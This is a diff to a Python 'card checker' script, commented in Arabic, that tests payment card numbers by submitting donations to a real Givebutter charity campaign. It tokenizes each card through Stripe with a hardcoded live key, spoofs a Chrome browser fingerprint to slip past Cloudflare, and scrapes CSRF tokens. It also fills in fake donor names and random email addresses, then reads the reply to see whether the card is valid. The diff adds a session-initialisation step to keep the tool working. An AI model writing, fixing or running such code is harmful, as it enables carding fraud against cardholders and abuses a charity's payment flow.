@@ -8,6 +8,7 @@ from curl_cffi.requests import AsyncSession
 # ═══════════════════ الإعدادات ═══════════════════
 STRIPE_PK = "pk_live_517qVRFEBuKNYj3GGrfRFn4DTvNfHqNs8CSXnjmdgbQ9qlum98lytMIwwnDlFQ6QCpBP1OBn3rNGf4lNVfR2VqMa1002t2ZLBrn"
 CAMPAIGN_ID = "230031"
+INIT_URL = f"https://givebutter.com/campaign-api/flow/session?campaign_id={CAMPAIGN_ID}"
 GIVEBUTTER_URL = "https://givebutter.com/campaign-api/flow/donate?step=checkout"
 EMBED_URL = "https://givebutter.com/embed/c/mfspdx"
 
@@ -20,21 +21,11 @@ async def check_givebutter(card_input):
     if len(yy) == 2: 
         yy = "20" + yy
 
-    # بنستخدم بصمة Chrome 124 عشان نعدي Cloudflare
     async with AsyncSession(impersonate="chrome124") as session:
         try:
-            # 1. فتح الصفحة عشان ناخد الـ cookies (cf_clearance) والـ session_id والـ csrf
+            # 1. فتح الصفحة عشان ناخد الـ cookies (cf_clearance) والـ csrf
             r = await session.get(EMBED_URL)
             html = r.text
-
-            # استخراج session_id
-            session_id = None
-            sid_match = re.search(r'"session_id"\s*:\s*"([a-f0-9-]{36})"', html)
-            if sid_match:
-                session_id = sid_match.group(1)
-            else:
-                # لو مش موجود في الـ HTML، بنعمل واحد (بعض الأحيان الموقع بيقبله)
-                session_id = str(uuid.uuid4())
 
             # استخراج csrf token
             csrf = None
@@ -47,10 +38,44 @@ async def check_givebutter(card_input):
             if not csrf:
                 return {"status": "ERROR", "message": "Could not extract CSRF token"}
 
-            print(f"[+] Session ID: {session_id}")
             print(f"[+] CSRF: {csrf[:15]}...")
 
-            # 2. Tokenize Card عبر Stripe
+            # 2. إنشاء Session جديدة (Initialize)
+            init_headers = {
+                "Accept": "application/json",
+                "Origin": "https://givebutter.com",
+                "Referer": EMBED_URL,
+                "x-csrf-token": csrf
+            }
+            init_payload = {
+                "campaign_id": CAMPAIGN_ID,
+                "embedded": "true",
+                "attribution_data": "gb.element.id=gVkO0p&gb.element.platform=squarespace"
+            }
+            
+            print("[*] Initializing session...")
+            init_r = await session.post(INIT_URL, json=init_payload, headers=init_headers)
+            print(f"[+] Init Status: {init_r.status_code}")
+            print(f"[+] Init Response: {init_r.text[:300]}")
+
+            if init_r.status_code not in (200, 201):
+                return {"status": "ERROR", "message": f"Init failed: {init_r.status_code}"}
+
+            init_json = init_r.json()
+            
+            # استخراج session_id من الرد
+            session_id = None
+            if "session" in init_json and "id" in init_json["session"]:
+                session_id = init_json["session"]["id"]
+            elif "id" in init_json:
+                session_id = init_json["id"]
+            
+            if not session_id:
+                return {"status": "ERROR", "message": f"No session_id in init response: {init_r.text[:200]}"}
+
+            print(f"[+] New Session ID: {session_id}")
+
+            # 3. Tokenize Card عبر Stripe
             stripe_headers = {
                 "Authorization": f"Bearer {STRIPE_PK}",
                 "Content-Type": "application/x-www-form-urlencoded",
@@ -86,8 +111,7 @@ async def check_givebutter(card_input):
 
             print(f"[+] Stripe Token: {stripe_token}")
 
-            # 3. إرسال الدونيشن لـ Givebutter
-            # بنبني الـ multipart/form-data يدوياً
+            # 4. إرسال الدونيشن لـ Givebutter
             boundary = "----WebKitFormBoundary" + uuid.uuid4().hex[:16]
             
             fields = {
@@ -97,7 +121,7 @@ async def check_givebutter(card_input):
                 "attribution_data": "gb.element.id=gVkO0p&gb.element.platform=squarespace",
                 "allow_contact": "1",
                 "company": "",
-                "payment_component": "stripe_digital_wallet_v2",
+                "payment_component": "card_v2",
                 "first_name": "Wafa",
                 "last_name": "Bro",
                 "email": f"wafa{random.randint(1000,9999)}@gmail.com",
@@ -109,7 +133,6 @@ async def check_givebutter(card_input):
                 "state": "WI",
                 "zipcode": "53072",
                 "country": "USA",
-                "payment_component": "card_v2",
                 "payment_method": "card",
                 "stripeSource": stripe_token,
                 "braintreeDeviceData": json.dumps({"correlation_id": str(uuid.uuid4())[:30]}),
@@ -118,7 +141,7 @@ async def check_givebutter(card_input):
                 "fee_covered": "0",
                 "timezone": "Africa/Cairo",
                 "ipq": "",
-                "cf-turnstile-response": "" # بنبعته فاضي لأن Cloudflare بيعدي أوتوماتيك
+                "cf-turnstile-response": ""
             }
 
             body_parts = []
@@ -143,14 +166,13 @@ async def check_givebutter(card_input):
             fr = await session.post(GIVEBUTTER_URL, data=body, headers=donate_headers)
             
             print(f"[+] Response Status: {fr.status_code}")
-            print(f"[+] Response Body: {fr.text[:300]}")
+            print(f"[+] Response Body: {fr.text[:500]}")
 
             if fr.status_code not in (200, 201):
                 return {"status": "ERROR", "message": f"HTTP {fr.status_code}: {fr.text[:100]}"}
 
             res_json = fr.json()
 
-            # 4. تحليل الرد
             if "errors" in res_json and res_json["errors"]:
                 if isinstance(res_json["errors"], dict):
                     err_msg = list(res_json["errors"].values())[0]
